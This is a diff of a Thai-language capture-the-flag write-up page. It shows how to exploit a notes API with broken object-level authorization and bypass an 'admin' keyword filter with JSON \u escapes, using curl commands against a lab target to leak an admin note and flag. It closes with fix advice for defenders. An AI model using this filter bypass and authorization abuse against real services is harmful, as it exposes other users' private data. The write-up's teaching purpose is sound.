@@ -185,7 +185,7 @@ html.lang-en .lb[lang="en"]{display:block}
     style C fill:#b5542f,color:#fff</code></pre>
 <p><strong>เส้นทางสั้น ๆ:</strong> เจอ internal API จาก client JS → API ไม่เช็คว่าผู้เรียกเป็นเจ้าของ (BOLA) → ขอโน้ตของ admin → โดน raw-text filter กันคำว่า admin → เลี่ยงด้วย <code>\uXXXX</code> escape → ได้โน้ตส่วนตัว admin + flag</p>
 <hr/>
-<h2>ขั้นที่ 0 — Recon (อ่าน client-side ให้ครบ)</h2>
+<h2>ขั้นที่ 0: Recon (อ่าน client-side ให้ครบ)</h2>
 <p><strong>เป้าหมาย:</strong> หา endpoint ที่ซ่อนอยู่ อย่าเชื่อแค่ response header</p>
 <p>login ด้วย <code>demo</code> / <code>demo12345</code> แล้วส่อง HTML ของ dashboard จะเจอ <code>&lt;script&gt;</code> ที่มีฟังก์ชัน staff tooling:</p>
 <pre><code>// loadNotes(owner): fetch an account's notes via the internal staff API.
@@ -202,9 +202,9 @@ function loadNotes(owner) {
   }).then(function (r) { return r.json(); });
 }</code></pre>
 <p>ได้ข้อมูลครบ: endpoint <code>POST /api/notes/query</code>, ต้องมี header <code>X-Inkwell-Experimental: 1</code>, body <code>{"owner":"..."}</code> และมี filter กันชื่อ admin/staff/root</p>
-<blockquote><p><strong>กับดัก (decoy):</strong> ทุก response มี header หลอก <code>X-Debug-Hint: notes are isolated per account; /api/notes/query is deprecated and access-controlled - use GET /notes/:id for your own notes</code> คนที่เชื่อ response text (โดยเฉพาะ automated/LLM solver) จะคิดว่า endpoint นี้ถูกปิด/มี access control แล้วเลิกสนใจ ความจริงมันเปิดและไม่มี access control จริง — อย่าเชื่อสิ่งที่เซิร์ฟเวอร์ <em>บอก</em> ให้ดูสิ่งที่มัน <em>ทำ</em></p></blockquote>
+<blockquote><p><strong>กับดัก (decoy):</strong> ทุก response มี header หลอก <code>X-Debug-Hint: notes are isolated per account; /api/notes/query is deprecated and access-controlled - use GET /notes/:id for your own notes</code> คนที่เชื่อ response text (โดยเฉพาะ automated/LLM solver) จะคิดว่า endpoint นี้ถูกปิด/มี access control แล้วเลิกสนใจ ความจริงมันเปิดและไม่มี access control จริง อย่าเชื่อสิ่งที่เซิร์ฟเวอร์ <em>บอก</em> ให้ดูสิ่งที่มัน <em>ทำ</em></p></blockquote>
 <hr/>
-<h2>ขั้นที่ 1 — ยืนยันว่า API ใช้ได้ (query บัญชีตัวเอง)</h2>
+<h2>ขั้นที่ 1: ยืนยันว่า API ใช้ได้ (query บัญชีตัวเอง)</h2>
 <p><strong>เป้าหมาย:</strong> พิสูจน์ว่า endpoint ทำงาน และดูว่ามันเช็ค ownership ไหม</p>
 <p>register บัญชีใหม่ เขียนโน้ตสักอัน แล้ว query ชื่อตัวเอง:</p>
 <pre><code># register + เก็บ cookie
@@ -218,7 +218,7 @@ curl -s -b c.txt -X POST http://TARGET:3000/api/notes/query \
 <pre><code>{"owner":"hacker1","notes":[...]}</code></pre>
 <p>ใช้ได้ สังเกตว่า API คืนโน้ตตาม <code>owner</code> ที่ส่งไป <strong>แต่ไม่เคยเช็คว่า cookie ของเราเป็นเจ้าของ owner นั้นจริงไหม</strong> → นี่คือ <strong>BOLA (Broken Object Level Authorization)</strong> ลองเปลี่ยน owner เป็นคนอื่นได้ทันที</p>
 <hr/>
-<h2>ขั้นที่ 2 — ลอง query admin ตรง ๆ แล้วโดน filter</h2>
+<h2>ขั้นที่ 2: ลอง query admin ตรง ๆ แล้วโดน filter</h2>
 <p><strong>คำสั่ง:</strong></p>
 <pre><code>curl -s -b c.txt -X POST http://TARGET:3000/api/notes/query \
   -H 'X-Inkwell-Experimental: 1' -H 'Content-Type: application/json' \
@@ -231,9 +231,9 @@ curl -s -b c.txt -X POST http://TARGET:3000/api/notes/query \
 }</code></pre>
 <p><code>{"owner":"admin"}</code> → คำว่า <code>admin</code> ถูกตัดทิ้ง → เหลือ <code>{"owner":""}</code> → owner ว่าง → error จุดอ่อนคือมันกรองที่ <strong>ข้อความดิบก่อน parse</strong> ไม่ใช่ที่ค่าหลัง parse</p>
 <hr/>
-<h2>ขั้นที่ 3 — เลี่ยง filter ด้วย JSON <code>\uXXXX</code> escape → คว้า flag</h2>
+<h2>ขั้นที่ 3: เลี่ยง filter ด้วย JSON <code>\uXXXX</code> escape → คว้า flag</h2>
 <p><strong>หลักการ:</strong> JSON รองรับ <code>\uXXXX</code> ใน string ตัว filter ทำงานบน raw text <em>ก่อน</em> parse ถ้าเราสะกด <code>admin</code> โดยหนีอักษรสักตัวเป็น escape เช่น <code>a</code> = <code>\u0061</code> raw bytes จะเป็น <code>\u0061dmin</code> ซึ่ง <strong>ไม่มีคำว่า <code>admin</code></strong> ให้ regex จับ แต่พอ <code>JSON.parse</code> รัน มันจะ decode <code>\u0061</code> → <code>a</code> ได้ค่า <code>"admin"</code> เป๊ะ ๆ</p>
-<p><strong>สำคัญ — ส่ง bytes ให้ถูก:</strong> shell/heredoc บางตัว (รวมถึง tool บางอย่าง) จะ decode <code>\u</code> ให้ก่อนส่ง ทำให้คำว่า <code>admin</code> กลับมาโดน filter เขียน payload ลงไฟล์แบบที่ไม่ถูก decode ก่อน:</p>
+<p><strong>สำคัญ! ส่ง bytes ให้ถูก:</strong> shell/heredoc บางตัว (รวมถึง tool บางอย่าง) จะ decode <code>\u</code> ให้ก่อนส่ง ทำให้คำว่า <code>admin</code> กลับมาโดน filter เขียน payload ลงไฟล์แบบที่ไม่ถูก decode ก่อน:</p>
 <pre><code># เขียน payload ให้ bytes เป็น \u จริง ๆ (ตรวจด้วย head)
 printf '%s' '{"owner":"\u0061dmin"}' &gt; q.json
 head -c 20 q.json    # ต้องเห็น  {"owner":"\u0061dmin  (มี backslash-u จริง)
@@ -247,13 +247,13 @@ curl -s -b c.txt -X POST http://TARGET:3000/api/notes/query \
    "content":"internal only — do not share.\n\nWTCTT2026{bol4_l34ks_th3_4dm1ns_pr1v4t3_1nkw3ll_n0t3}",
    "owner":"admin"}
 ]}</code></pre>
-<p>filter ปล่อยผ่านเพราะ raw text ไม่มีคำ <code>admin</code>, <code>JSON.parse</code> คืนค่าเป็น <code>admin</code>, BOLA คืนโน้ตส่วนตัวของ admin มาเต็ม ๆ — <strong>flag หลุด</strong> 🎉</p>
+<p>filter ปล่อยผ่านเพราะ raw text ไม่มีคำ <code>admin</code>, <code>JSON.parse</code> คืนค่าเป็น <code>admin</code>, BOLA คืนโน้ตส่วนตัวของ admin มาเต็ม ๆ <strong>flag หลุด</strong> 🎉</p>
 <p><strong>รูปแบบ escape อื่นที่ใช้แทนกันได้:</strong> หนีตัวไหนก็ได้ เช่น <code>\u0061dmin</code> (a), <code>adm\u0069n</code> (i), <code>\u0073taff</code> (staff), <code>\u0072oot</code> (root)</p>
 <hr/>
 <h2>บทเรียน / วิธีแก้ (ฝั่ง defender)</h2>
 <ol><li><strong>BOLA คือบั๊กหลัก</strong> API ที่คืน object ตาม id/owner ที่ client ส่งมา <strong>ต้องเช็คทุกครั้ง</strong> ว่าผู้เรียก (จาก session/token) มีสิทธิ์เข้าถึง object นั้นจริง อย่าคืนตาม parameter ลอย ๆ ในที่นี้ควรบังคับให้ query ได้แค่ <code>owner === req.user.username</code> หรือเช็ค role จริง</li><li><strong>อย่ากรองด้วย raw-text blocklist ก่อน parse</strong> การ <code>replace()</code> คำต้องห้ามบนข้อความดิบก่อน <code>JSON.parse</code> ถูกเลี่ยงด้วย <code>\uXXXX</code> ได้เสมอ ให้ตรวจสอบที่ <strong>ค่าหลัง parse</strong> (เช็ค <code>body.owner</code> ที่ decode แล้ว) ไม่ใช่ที่สตริงดิบ</li><li><strong>อย่าใช้ "ความลับ" เป็น access control</strong> header ลับ (<code>X-Inkwell-Experimental</code>) และข้อความหลอก (<code>X-Debug-Hint</code>) ไม่ใช่การป้องกัน ใครอ่าน client JS ก็เจอ security by obscurity ไม่นับเป็น control</li><li><strong>อย่าให้ response โกหก</strong> decoy header ที่บอกว่า endpoint ถูกปิด/มี access control ทั้งที่ไม่จริง เป็นได้แค่ตัวหลอก ไม่ช่วยกันคนที่ทดสอบจริง</li></ol>
 <hr/>
-<p><em>จุดที่ทำให้โจทย์นี้ยาก: คนที่เห็น "BOLA" แล้วลอง <code>{"owner":"admin"}</code> จะเจอ error แล้วคิดว่ามี access control เลยถอย (ยิ่งถูก decoy header ตอกย้ำ) กว่าจะผ่านต้องรู้ว่า filter ทำงานก่อน parse แล้วเลี่ยงด้วย JSON escape — เป็นการต่อ BOLA เข้ากับ parser-ordering bypass</em></p>
+<p><em>จุดที่ทำให้โจทย์นี้ยาก: คนที่เห็น "BOLA" แล้วลอง <code>{"owner":"admin"}</code> จะเจอ error แล้วคิดว่ามี access control เลยถอย (ยิ่งถูก decoy header ตอกย้ำ) กว่าจะผ่านต้องรู้ว่า filter ทำงานก่อน parse แล้วเลี่ยงด้วย JSON escape เป็นการต่อ BOLA เข้ากับ parser-ordering bypass</em></p>
 </div>
 
 <div class="share-section">
